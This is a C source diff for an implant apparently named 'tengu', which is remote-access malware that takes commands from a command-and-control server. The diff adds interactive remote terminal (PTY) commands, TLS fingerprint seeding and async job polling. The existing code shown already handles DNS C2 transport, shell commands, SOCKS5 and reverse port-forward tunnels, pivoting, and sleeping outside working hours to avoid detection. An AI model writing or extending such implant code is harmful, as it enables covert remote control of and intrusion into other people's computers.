@@ -6,6 +6,7 @@
 #include <unistd.h>
 
 #include "tengu.h"
+#include "tls_profile.h"
 
 // ChaCha20 session state (declared in tengu.h as externs)
 uint8_t g_chacha_key[32] = {0};
@@ -155,6 +156,24 @@ static void dispatch_job(uint32_t cmd, uint32_t req_id, Parser* p) {
         if (s) { cmd_shell(req_id, s); free(s); }
         break;
     }
+
+    case TENGU_PTY_START: {
+        char* s = parser_str(p);
+        cmd_pty_start(req_id, s ? s : "");
+        free(s);
+        break;
+    }
+
+    case TENGU_PTY_SEND: {
+        char* s = parser_str(p);
+        cmd_pty_send(req_id, s ? s : "");
+        free(s);
+        break;
+    }
+
+    case TENGU_PTY_STOP:
+        cmd_pty_stop(req_id);
+        break;
 
     case TENGU_PWD:
         cmd_pwd(req_id);
@@ -470,6 +489,7 @@ int main(void) {
     srand((unsigned int)time(NULL) ^ (unsigned int)getpid());
 
     config_parse(s_config_bytes, sizeof(s_config_bytes));
+    tengu_tls_profile_seed((unsigned int)(time(NULL) ^ (uintptr_t)&g_config ^ getpid()));
 
     switch (g_config.transport) {
     case 1:  g_c2_post = dns_c2_post;       break;
@@ -522,7 +542,8 @@ int main(void) {
             exit(0);
 
         // No sleep when tunnels or pivot server are active - need fast polling.
-        if (!socks5_active() && !rportfwd_active() && !pivot_server_active()) {
+        if (!socks5_active() && !rportfwd_active() && !pivot_server_active()
+            && !pty_session_active() && !async_job_active()) {
             if (!in_working_hours()) {
                 sleep(sleep_until_working_hours());
                 continue;
@@ -541,6 +562,8 @@ int main(void) {
             process_response(resp, resp_len);
             free(resp);
         }
+
+        async_job_poll();
 
         // Drain any data pending on active tunnels.
         socks5_collect_data();
